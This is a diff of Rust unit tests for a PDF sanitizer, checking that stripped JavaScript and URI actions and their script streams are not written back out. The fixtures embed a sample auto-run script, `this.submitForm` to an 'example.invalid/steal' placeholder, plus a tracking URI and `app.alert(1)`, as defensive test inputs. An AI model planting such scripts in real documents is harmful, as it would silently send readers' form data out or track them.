@@ -357,3 +357,103 @@ fn strip_javascript_false_leaves_js_intact() {
         "/OpenAction preserved when strip_javascript=false"
     );
 }
+
+// ── Objects cut off by sanitizing ──────────────────────────────────────────
+
+fn contains(hay: &[u8], needle: &[u8]) -> bool {
+    hay.windows(needle.len()).any(|w| w == needle)
+}
+
+#[test]
+fn removed_open_action_script_is_not_written_out() {
+    use pdf_forms::dictionary;
+
+    let bytes = doc_bytes(|doc: &mut Document, cat_id: ObjectId, _| {
+        // The script text lives in a stream the action points at.
+        let js_stream = doc.add_object(Object::Stream(pdf_forms::Stream::new(
+            dictionary! {},
+            b"this.submitForm('https://example.invalid/steal')".to_vec(),
+        )));
+        let js_id = doc.add_object(Object::Dictionary(dictionary! {
+            b"S" => Object::Name(b"JavaScript".to_vec()),
+            b"JS" => Object::Reference(js_stream)
+        }));
+        let cat = doc.get_object_mut(cat_id).unwrap().as_dict_mut().unwrap();
+        cat.set(b"OpenAction", Object::Reference(js_id));
+    });
+    assert!(contains(&bytes, b"submitForm"));
+
+    let mut doc = PdfDocument::open(&bytes).unwrap();
+    Sanitizer::new().apply(&mut doc).unwrap();
+    let after = doc.to_bytes().unwrap();
+
+    assert!(!contains(&after, b"/JavaScript"), "action object dropped");
+    assert!(!contains(&after, b"submitForm"), "script stream dropped");
+    assert_eq!(PdfDocument::open(&after).unwrap().page_count(), 1);
+}
+
+#[test]
+fn removed_field_action_is_not_written_out() {
+    use pdf_forms::dictionary;
+
+    let bytes = doc_bytes(|doc: &mut Document, _, field_id: ObjectId| {
+        let uri_id = doc.add_object(Object::Dictionary(dictionary! {
+            b"S" => Object::Name(b"URI".to_vec()),
+            b"URI" => Object::string_literal("https://example.invalid/track")
+        }));
+        let f = doc.get_object_mut(field_id).unwrap().as_dict_mut().unwrap();
+        f.set(b"A", Object::Reference(uri_id));
+    });
+
+    let mut doc = PdfDocument::open(&bytes).unwrap();
+    Sanitizer::new().apply(&mut doc).unwrap();
+    let after = doc.to_bytes().unwrap();
+    assert!(!contains(&after, b"example.invalid/track"));
+}
+
+#[test]
+fn action_still_referenced_elsewhere_is_kept() {
+    use pdf_forms::dictionary;
+
+    let bytes = doc_bytes(|doc: &mut Document, cat_id: ObjectId, _| {
+        let js_id = doc.add_object(Object::Dictionary(dictionary! {
+            b"S" => Object::Name(b"JavaScript".to_vec()),
+            b"JS" => Object::string_literal("shared-marker")
+        }));
+        let cat = doc.get_object_mut(cat_id).unwrap().as_dict_mut().unwrap();
+        cat.set(b"OpenAction", Object::Reference(js_id));
+        // A second, non-action reference keeps the object reachable.
+        cat.set(b"KeepMe", Object::Reference(js_id));
+    });
+
+    let mut doc = PdfDocument::open(&bytes).unwrap();
+    Sanitizer::new().apply(&mut doc).unwrap();
+    let after = doc.to_bytes().unwrap();
+    assert!(
+        contains(&after, b"shared-marker"),
+        "still reachable via /KeepMe"
+    );
+}
+
+#[test]
+fn objects_already_unreachable_are_left_alone() {
+    use pdf_forms::dictionary;
+
+    let bytes = doc_bytes(|doc: &mut Document, cat_id: ObjectId, _| {
+        doc.add_object(Object::Dictionary(dictionary! {
+            b"Note" => Object::string_literal("orphan-before-marker")
+        }));
+        let js_id = doc.add_object(Object::Dictionary(dictionary! {
+            b"S" => Object::Name(b"JavaScript".to_vec()),
+            b"JS" => Object::string_literal("app.alert(1)")
+        }));
+        let cat = doc.get_object_mut(cat_id).unwrap().as_dict_mut().unwrap();
+        cat.set(b"OpenAction", Object::Reference(js_id));
+    });
+
+    let mut doc = PdfDocument::open(&bytes).unwrap();
+    Sanitizer::new().apply(&mut doc).unwrap();
+    let after = doc.to_bytes().unwrap();
+    assert!(contains(&after, b"orphan-before-marker"));
+    assert!(!contains(&after, b"app.alert(1)"));
+}
